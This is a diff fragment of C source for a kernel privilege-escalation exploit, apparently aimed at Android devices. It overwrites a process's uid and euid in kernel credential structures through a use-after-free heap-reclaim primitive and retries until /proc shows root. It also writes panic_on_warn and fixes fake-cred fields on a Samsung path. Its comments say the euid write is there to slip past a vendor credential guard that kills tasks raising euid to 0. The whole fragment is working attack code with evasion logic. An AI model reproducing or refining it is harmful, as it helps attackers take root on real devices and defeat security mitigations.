+         * The second write is what lets the child skip setuid(0).  A vendor
+         * credential guard (BBK secureguard family) kills the task on the
+         * syscall exit when a uid-2000 caller raises euid to 0; the kill is
+         * silent, so the run looks like a plant failure (`child report
+         * missing`, `child exit status=0`).  Writing euid in place is the
+         * same primitive as the uid write and no syscall observes it.
+         */
+        const struct
         {
-            int uid;
+            unsigned long long off;
+            const char *what;
+            int idx;
+        } stages[] = {
+            {CRED_UID_OFF, "uid", 0},
+            {CRED_EUID_OFF, "euid", 1},
+        };
 
-            memset(&r, 0, sizeof(r));
-            logf("[+] plant attempt %d/6\n", a + 1);
-            /* Same reason as the permissive path: each attempt needs empty
-             * queues, otherwise phase 1 fills them and the burst is all
-             * EAGAIN. */
-            pool_reset();
-            run_plant(R + CRED_UID_OFF, 1, 0, &r, raw);
-            if (!r.ok)
-                continue;
-            /*
-             * run_plant() only proves that the victim slab was reclaimed and
-             * the target reaped; it cannot prove the stale rb_erase ran on
-             * the payload.  If the free lands after the phase-1 burst, the
-             * page is reclaimed again after the zombie, i.e. after the
-             * erase already passed.  The child's uid is the ground truth,
-             * so retry the whole plant until the write actually lands.
-             */
-            uid = proc_uid(C);
-            if (uid == 0)
+        for (unsigned s = 0; s < sizeof(stages) / sizeof(stages[0]); s++)
+        {
+            struct plant_res r;
+            int landed = 0;
+
+            for (int a = 0; a < 6 && !landed; a++)
             {
-                landed = 1;
-                break;
+                int id;
+
+                memset(&r, 0, sizeof(r));
+                logf("[+] %s plant attempt %d/6\n", stages[s].what, a + 1);
+                /* Fresh queues per attempt: the previous attempt's payloads
+                 * are dead weight, and a burst that starts inside full
+                 * queues sends only EAGAIN and can never reclaim. */
+                pool_reset();
+                run_plant(R + stages[s].off, 1, 0, &r, raw);
+                if (!r.ok)
+                    continue;
+                /*
+                 * run_plant() only proves the victim slab was reclaimed; a
+                 * late free can recycle the page after the burst, so the
+                 * erase already passed.  /proc is the ground truth for both
+                 * words, and a missed one is retried.
+                 */
+                id = proc_id(C, "\nUid:", stages[s].idx);
+                if (id == 0)
+                {
+                    landed = 1;
+                    break;
+                }
+                logf("[!] %s plant %d left child %s=%d; retrying\n",
+                     stages[s].what, a + 1, stages[s].what, id);
             }
-            logf("[!] plant %d left child uid=%d; retrying\n", a + 1, uid);
+            if (!landed)
+                park_forever(stages[s].idx ? "no euid plant"
+                                           : "no successful plant");
         }
-        if (!landed)
-            park_forever("no successful plant");
     }
     else
     {
@@ -4024,18 +4424,20 @@ int main(int argc, char **argv)
             stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
                         "panic_on_warn", raw, NULL))
             park_forever("panic_on_warn write failed");
-        if (g_samsung_stage)
-        {
-            /*
-             * SamTimer repairs uid/euid after the erase.  The conf-driven
-             * fake-cred payload already zeroes both, but the repair is cheap
-             * and keeps the Samsung path identical to the tested chain.
-             */
-            if (stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL))
-                park_forever("fake uid fix failed");
-            if (stage_write(fc.A + CRED_EUID_OFF, 0, "fake_euid", raw, NULL))
-                park_forever("fake euid fix failed");
-        }
+        /*
+         * rb_erase finishes with rb_set_parent_color(child, parent, RB_BLACK),
+         * which stores parent|1 into the fake cred's first 8 bytes.  usage
+         * takes the low half; uid takes the high half, i.e. the high 32 bits
+         * of a kernel address (0xffffff80/0xffffff88, read back as a negative
+         * uid).  SamTimer has always repaired uid/euid after the erase; do it
+         * on every fake-cred path, because a non-zero uid turns the worker's
+         * execve() into a setuid transition and cap_bprm then intersects the
+         * permitted set with the stale one.
+         */
+        if (stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL))
+            park_forever("fake uid fix failed");
+        if (stage_write(fc.A + CRED_EUID_OFF, 0, "fake_euid", raw, NULL))
+            park_forever("fake euid fix failed");
     }
     logf("[+] cred writes landed, waking child\n");
 
@@ -4053,15 +4455,19 @@ int main(int argc, char **argv)
         close(st_fd);
         if (rn == (ssize_t)sizeof(rep) && rep.magic == CHILD_MAGIC)
         {
-            logf("[+] child report uid=%d euid=%d setuid(0)=%d errno=%d resuid=%d/%d/%d\n",
+            logf("[+] child report uid=%d euid=%d setuid(0)=%d errno=%d "
+                 "resuid=%d/%d/%d\n",
                  rep.uid, rep.euid, rep.setuid_ret, rep.setuid_errno,
                  rep.ruid, rep.reuid, rep.rsuid);
-            if (rep.setuid_ret != 0 || rep.reuid != 0)
+            if (rep.skipped)
+                logf("[+] setuid(0) not issued: euid was planted\n");
+            if (rep.reuid != 0)
                 logf("[!] child did not reach euid 0\n");
         }
         else
         {
-            logf("[!] child report missing (n=%zd)\n", rn);
+            logf("[!] child report missing (n=%zd); the child died before it "
+                 "could report\n", rn);
         }
     }
 
